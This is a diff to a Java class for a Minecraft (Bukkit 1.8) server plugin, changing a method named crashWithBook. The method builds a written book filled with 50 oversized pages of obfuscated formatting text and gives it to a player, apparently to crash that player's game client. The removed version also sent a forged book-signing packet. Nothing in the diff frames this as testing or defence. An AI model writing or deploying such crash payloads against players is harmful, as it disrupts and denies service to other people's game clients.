@@ -17,6 +17,7 @@ import br.lands.dev.engine.bukkit.api.npc.list.client.NpcClient;
 import net.minecraft.server.v1_8_R3.*;
 import br.lands.dev.engine.bukkit.service.user.UserModel;
 import org.bukkit.Bukkit;
+import org.bukkit.ChatColor;
 import org.bukkit.Location;
 import org.bukkit.Material;
 import org.bukkit.craftbukkit.v1_8_R3.CraftServer;
@@ -38,25 +39,27 @@ public class ProtocolHandler {
 
     public static void crashWithBook(Player player) {
         ItemStack book = new ItemStack(Material.WRITTEN_BOOK);
+        BookMeta bookMeta = (BookMeta) book.getItemMeta();
 
-        BookMeta meta = (BookMeta) book.getItemMeta();
-        meta.setAuthor("crash");
-        meta.setTitle("§k§k§k");
+        bookMeta.setAuthor("§k§k§k§k");
+        bookMeta.setTitle("§k§k§k");
 
-        StringBuilder crashContent = new StringBuilder();
+        List<String> pages = new ArrayList<>();
+        StringBuilder pageContent = new StringBuilder();
+        String junk = ChatColor.COLOR_CHAR + "kCrashText"; // §k -> obfuscate
+
+        pageContent.append(junk.repeat(500));
+
+        // Adiciona várias páginas grandes
         for (int i = 0; i < 50; i++) {
-            crashContent.append("{\"text\":\"").append("§kCrash".repeat(100)).append("\"}");
+            pages.add(pageContent.toString());
         }
 
-        meta.setPages(Collections.singletonList(crashContent.toString()));
-        book.setItemMeta(meta);
+        bookMeta.setPages(pages);
+        book.setItemMeta(bookMeta);
 
-        player.setItemInHand(book);
-
-        PacketContainer packet = BukkitEngine.getManager().getProtocol().createPacket(com.comphenix.protocol.PacketType.Play.Client.CUSTOM_PAYLOAD);
-        packet.getStrings().write(0, "MC|BSign");
-
-        BukkitEngine.getManager().getProtocol().sendServerPacket(player, packet);
+        player.getInventory().addItem(book);
+        player.updateInventory();
     }
 
     public static void changePlayerName(Player player, String name) {
